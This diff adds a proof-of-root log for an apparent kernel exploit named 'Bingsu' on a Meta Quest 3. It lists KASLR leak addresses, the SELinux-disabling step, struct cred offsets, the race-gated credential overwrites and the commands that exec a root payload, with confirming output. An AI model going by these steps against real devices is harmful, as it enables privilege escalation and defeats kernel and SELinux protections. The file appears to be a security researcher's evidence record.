@@ -1,0 +1,90 @@
+Bingsu root proof - boot c1f84dab
+=================================
+
+Device:   Meta Quest 3, serial REDACTED (eureka)
+Kernel:   5.10.252-g3da587732ff5
+Date:     2026-12-13, ~20:59 PST
+Boot ID:  c1f84dab-5c89-41b7-be28-6a03ab40fd7f
+
+Result: real uid=0 with full capabilities on the running boot, obtained by
+the Bingsu runtime-only primitive. No partition was formatted, flashed,
+remounted, or written.
+
+KASLR
+-----
+filterprobe2 WARN leak:  x28 = 0xffffffd8380e1d38
+_ctype base:             0xffffffc009ee1d38
+slide:                   0x182e200000
+
+stub15:                  0xffffffd8376400c0
+selinux_state:           0xffffffd838b531d8
+
+SELinux
+-------
+bingsu_gate.sh 0xffffffd838b531d8 1 0xffffffd8376400c0 1 any 8 ...
+landed on the first uar_exp_retry attempt (evidence: retry6.log):
+
+  [1] ooo=1 after=1 rmem=0 backlog=0 ... send_us=305.4 gate=1 ... retry=0
+  GATE ok attempt=1 victim=10694 q=10695 ooo=1 after=1
+  SURVIVED uid=2000 euid=2000
+
+  getenforce -> Permissive, /sys/fs/selinux/enforce -> 0
+
+Credential leak
+---------------
+nohup ./bingsu_hold_fast 219 /data/local/tmp/bingsu_go \
+      /data/local/tmp/bingsu_fastid.sh fast > bingsu_hold.log 2>&1 &
+
+  Bingsu hold pid=20022 uid=2000 euid=2000 id=219 ... mode=fast
+  BINGSU_CRED=0xffffff87847dd840 site=0xffffffd83640b370 pid=20022
+
+Targets (struct cred on this kernel):
+  euid        = cred + 0x14 = 0xffffff87847dd854
+  securebits  = cred + 0x24 = 0xffffff87847dd864
+  cap_bset    = cred + 0x40 = 0xffffff87847dd880
+
+Fast-path gates (one subtract each, never repeated)
+---------------------------------------------------
+euid:       2000 -> 0     landed attempt 4   (g_euid.status)
+  win: send_us=285.6 gate=1 rmem=0
+  /proc/20022/status: Uid: 2000 0 2000 2000
+
+securebits: 47 -> 0       landed attempt 8   (er.log, uar_exp_er)
+  win: send_us=294.7 gate=1 rmem=0
+  /data/local/tmp/bingsu_securebits -> 0
+
+cap_bset:   0xc0 - 0xc1 -> 0xffffffff   landed attempt 7 (g_cap.status)
+  win: send_us=291.0 gate=1 rmem=0
+  /proc/20022/status: CapBnd: 00000000ffffffff
+
+Release
+-------
+touch /data/local/tmp/bingsu_go
+bingsu_hold_fast fast_ready(): euid 0 + securebits 0 + full CapBnd -> exec
+/data/local/tmp/asuid 0 /system/bin/sh /data/local/tmp/bingsu_fastid.sh
+
+bingsu_hold.log (evidence):
+  PRE uid=2000/0/2000/2000
+  PRE SECUREBITS=0
+  BINGSU_ROOT_OK
+  EXEC asuid payload=/data/local/tmp/bingsu_fastid.sh
+  FASTID uid=0 euid=0 context=u:r:shell:s0
+  uid=0(root) gid=0(root) groups=0(root) context=u:r:shell:s0
+  Uid:  0 0 0 0
+  Gid:  0 0 0 0
+  CapPrm: 00000000ffffffff
+  CapEff: 00000000ffffffff
+  CapBnd: 00000000ffffffff
+
+Notes
+-----
+* Every win above is a real SURVIVED followed by an on-device field read; the
+  final uid=0 comes from /system/bin/id executed through asuid 0.
+* The diagnostic payload ran id and exited, so no root process is left
+  running. Re-rooting the boot means rerunning the three gates on a fresh
+  holder cred (SELinux stays Permissive until reboot).
+* Gate wins and misses are strongly bimodal: wins have send_us ~285-305 us
+  and rmem=0; misses return the old send early with EAGAIN and rmem=1344.
+  Ports were varied per attempt (attempt*137) in this run.
+* Runtime only: the primitive wrote kernel memory (selinux_state, cred
+  fields). No block device or filesystem was modified.
